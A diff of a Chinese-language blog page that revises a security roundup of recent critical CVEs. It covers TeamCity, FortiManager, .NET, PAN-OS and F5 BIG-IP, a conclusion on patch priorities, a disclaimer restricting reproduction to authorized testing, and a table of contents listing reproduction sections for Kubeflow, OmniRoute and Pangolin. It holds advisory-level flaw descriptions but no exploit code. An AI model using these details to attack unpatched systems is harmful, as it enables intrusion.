-<td>构建代理注册处授权绕过，未认证可冒充&#x2F;接管合法 agent；影响 2026.1.7 &#x2F; 2026.2.3 &#x2F; 2026.3 之前版本；12-03 起蜜罐可见利用尝试，<strong>无公开 PoC</strong></td>
+<td>9.1，构建代理注册处的授权绕过，未认证可冒充或接管合法 agent。影响 2026.1.7 &#x2F; 2026.2.3 &#x2F; 2026.3 之前的版本。12 月 3 日起蜜罐里能看到尝试，暂无公开 PoC</td>
 </tr>
 <tr>
-<td>CVE-2026-147577（9.6）</td>
-<td>Fortinet FortiAnalyzer &#x2F; FortiManager</td>
-<td>管理口认证不当，未认证即可执行命令；<strong>已观察到针对 FortiManager 的在野攻击</strong>；修复 8.0.3 &#x2F; 7.6.9</td>
+<td>CVE-2026-147577</td>
+<td>FortiAnalyzer &#x2F; FortiManager</td>
+<td>9.6，管理口认证不当，未认证即可执行命令，已经打到 FortiManager。修复 8.0.3 &#x2F; 7.6.9</td>
 </tr>
 <tr>
 <td>CVE-2026-142748</td>
-<td>Microsoft .NET Framework</td>
-<td>ASP.NET 动态编译管道代码注入，未认证 RCE；KEV 标注<strong>已知勒索利用</strong></td>
+<td>.NET Framework</td>
+<td>ASP.NET 动态编译管道代码注入，未认证 RCE，KEV 标了已知勒索利用</td>
 </tr>
 <tr>
 <td>CVE-2026-0342</td>
-<td>Palo Alto PAN-OS</td>
-<td>SAML 响应校验不当：可造成 DoS，或让防火墙向内部服务发起未授权请求，反复触发会重启进维护模式（<strong>不是</strong>“伪造断言登录”，此处更正）</td>
+<td>PAN-OS</td>
+<td>SAML 响应校验不当，可以打 DoS，或让防火墙向内部服务发未授权请求，反复触发会重启进维护模式。不是伪造断言登录，上一版写错了，这里更正</td>
 </tr>
 <tr>
 <td>CVE-2026-145717</td>
 <td>F5 BIG-IP APM</td>
-<td>动态求值注入，需已配置 APM</td>
+<td>动态求值注入，需要已经配置 APM</td>
 </tr>
 </tbody></table>
-<p>这几条优先级高于分数更漂亮的洞：有利用证据、没 PoC，意味着”你没法自己验证有没有被打”，只能靠补丁 + 日志排查。</p>
-<hr>
-<h2 id="五、结论"><a href="#五、结论" class="headerlink" title="五、结论"></a>五、结论</h2><ul>
-<li>要<strong>立刻能验证</strong>的：Kubeflow 和 OmniRoute，照着上面的命令在<strong>自己的</strong>测试环境跑一遍，能复现就先修；</li>
-<li>要<strong>立刻排查</strong>的：TeamCity、FortiManager、.NET、PAN-OS、F5——看资产、看版本、看日志；</li>
-<li>Pangolin 这类多租户面板，重点查”跨组织绑定”这种访问控制逻辑，而不是等 PoC。</li>
-</ul>
-<hr>
+<h2 id="最后"><a href="#最后" class="headerlink" title="最后"></a>最后</h2><p>Kubeflow 和 OmniRoute 适合先在自己的环境里验证，几条命令就能确认；TeamCity、FortiManager、.NET 先看版本和日志，补丁比复现重要。Pangolin 这类多租户面板，问题出在访问控制逻辑上，target 相关的接口值得单独审一遍。</p>
 <blockquote>
-<p>📌 <strong>免责声明</strong>：本文所有复现步骤仅用于自有环境的授权测试与防御验证。Kubeflow 部分只提供<strong>只读</strong>验证命令，写操作请勿对非授权集群执行；OmniRoute 的 PoC 来自作者公开报告，请勿用于未授权目标。</p>
-<p>数据来源：CISA KEV 2026.12.10、NVD、GitHub Advisory Database、watchTowr &#x2F; Intigriti 公开报告</p>
-<p>生成时间：2026-12-11 19:10</p>
+<p>数据来源：CISA KEV 2026.12.10、NVD、GitHub Advisory Database。复现步骤仅用于自有环境的授权测试；Kubeflow 部分只做只读验证，不要对非授权集群执行写操作。</p>
 </blockquote>
 
     </div>
@@ -494,7 +452,7 @@
 
       <!--noindex-->
       <div class="post-toc-wrap sidebar-panel">
-          <div class="post-toc motion-element"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%B8%80%E3%80%81Kubeflow-Model-Registry%EF%BC%9A%E8%B7%A8%E7%A7%9F%E6%88%B7%E8%AF%BB%E5%86%99%E6%A8%A1%E5%9E%8B%E4%BB%93%E5%BA%93%EF%BC%889-9%EF%BC%89"><span class="nav-number">1.</span> <span class="nav-text">一、Kubeflow Model Registry：跨租户读写模型仓库（9.9）</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%B8%BA%E4%BB%80%E4%B9%88%E5%8D%B1%E9%99%A9"><span class="nav-number">1.1.</span> <span class="nav-text">为什么危险</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%89%8D%E7%BD%AE%E6%9D%A1%E4%BB%B6"><span class="nav-number">1.2.</span> <span class="nav-text">前置条件</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%A4%8D%E7%8E%B0%E6%AD%A5%E9%AA%A4"><span class="nav-number">1.3.</span> <span class="nav-text">复现步骤</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%8D%B1%E5%AE%B3%E9%AA%8C%E8%AF%81%EF%BC%88%E5%8F%AA%E8%AF%BB%EF%BC%89"><span class="nav-number">1.4.</span> <span class="nav-text">危害验证（只读）</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E8%87%AA%E6%9F%A5"><span class="nav-number">1.5.</span> <span class="nav-text">自查</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%BF%AE%E5%A4%8D"><span class="nav-number">1.6.</span> <span class="nav-text">修复</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%BA%8C%E3%80%81OmniRoute-api-acp-agents-%E6%9C%AA%E8%AE%A4%E8%AF%81%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%EF%BC%889-8-9-5%EF%BC%89"><span class="nav-number">2.</span> <span class="nav-text">二、OmniRoute &#x2F;api&#x2F;acp&#x2F;agents 未认证命令执行（9.8 &#x2F; 9.5）</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%85%B3%E9%94%AE%E7%82%B9"><span class="nav-number">2.1.</span> <span class="nav-text">关键点</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%A4%8D%E7%8E%B0%E6%AD%A5%E9%AA%A4%EF%BC%88%E4%BD%9C%E8%80%85%E5%85%AC%E5%BC%80%E7%9A%84%E6%B5%81%E7%A8%8B%EF%BC%89"><span class="nav-number">2.2.</span> <span class="nav-text">复现步骤（作者公开的流程）</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%BF%AE%E5%A4%8D-1"><span class="nav-number">2.3.</span> <span class="nav-text">修复</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%B8%89%E3%80%81Pangolin-%E8%B7%A8%E7%BB%84%E7%BB%87-target-%E7%BB%91%E5%AE%9A%EF%BC%8C%E5%80%9F%E5%8F%97%E5%AE%B3%E8%80%85%E9%9A%A7%E9%81%93%E6%89%93%E5%86%85%E7%BD%91%EF%BC%889-3%E2%80%939-6%EF%BC%89"><span class="nav-number">3.</span> <span class="nav-text">三、Pangolin 跨组织 target 绑定，借受害者隧道打内网（9.3–9.6）</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%89%8D%E7%BD%AE%E6%9D%A1%E4%BB%B6-1"><span class="nav-number">3.1.</span> <span class="nav-text">前置条件</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%A4%8D%E7%8E%B0%E6%80%9D%E8%B7%AF"><span class="nav-number">3.2.</span> <span class="nav-text">复现思路</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%BF%AE%E5%A4%8D-2"><span class="nav-number">3.3.</span> <span class="nav-text">修复</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E5%9B%9B%E3%80%81%E5%B7%B2%E7%A1%AE%E8%AE%A4%E5%9C%A8%E9%87%8E%E5%88%A9%E7%94%A8%EF%BC%8C%E4%BD%86%E6%B2%A1%E6%9C%89%E5%85%AC%E5%BC%80-PoC"><span class="nav-number">4.</span> <span class="nav-text">四、已确认在野利用，但没有公开 PoC</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%BA%94%E3%80%81%E7%BB%93%E8%AE%BA"><span class="nav-number">5.</span> <span class="nav-text">五、结论</span></a></li></ol></div>
+          <div class="post-toc motion-element"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%B8%80%E3%80%81Kubeflow-Model-Registry-%E8%B7%A8%E7%A7%9F%E6%88%B7%E8%AF%BB%E5%86%99%EF%BC%88CVE-2026-63631%EF%BC%8C9-9%EF%BC%89"><span class="nav-number">1.</span> <span class="nav-text">一、Kubeflow Model Registry 跨租户读写（CVE-2026-63631，9.9）</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E9%97%AE%E9%A2%98"><span class="nav-number">1.1.</span> <span class="nav-text">问题</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%A4%8D%E7%8E%B0"><span class="nav-number">1.2.</span> <span class="nav-text">复现</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E8%87%AA%E6%9F%A5"><span class="nav-number">1.3.</span> <span class="nav-text">自查</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%BF%AE%E5%A4%8D"><span class="nav-number">1.4.</span> <span class="nav-text">修复</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%BA%8C%E3%80%81OmniRoute-%E8%87%AA%E5%AE%9A%E4%B9%89-agent-%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%EF%BC%88CVE-2026-149132-CVE-2026-88062%EF%BC%8C9-8-9-5%EF%BC%89"><span class="nav-number">2.</span> <span class="nav-text">二、OmniRoute 自定义 agent 命令执行（CVE-2026-149132 &#x2F; CVE-2026-88062，9.8 &#x2F; 9.5）</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%A4%8D%E7%8E%B0-1"><span class="nav-number">2.1.</span> <span class="nav-text">复现</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%B8%89%E3%80%81Pangolin-%E8%B7%A8%E7%BB%84%E7%BB%87-target-%E7%BB%91%E5%AE%9A%EF%BC%88CVE-2026-149967%EF%BC%8C9-3%E2%80%939-6%EF%BC%89"><span class="nav-number">3.</span> <span class="nav-text">三、Pangolin 跨组织 target 绑定（CVE-2026-149967，9.3–9.6）</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E5%9B%9B%E3%80%81%E5%B7%B2%E7%BB%8F%E5%9C%A8%E6%89%93%E7%9A%84%E5%87%A0%E4%B8%AA"><span class="nav-number">4.</span> <span class="nav-text">四、已经在打的几个</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%9C%80%E5%90%8E"><span class="nav-number">5.</span> <span class="nav-text">最后</span></a></li></ol></div>
       </div>
       <!--/noindex-->
 
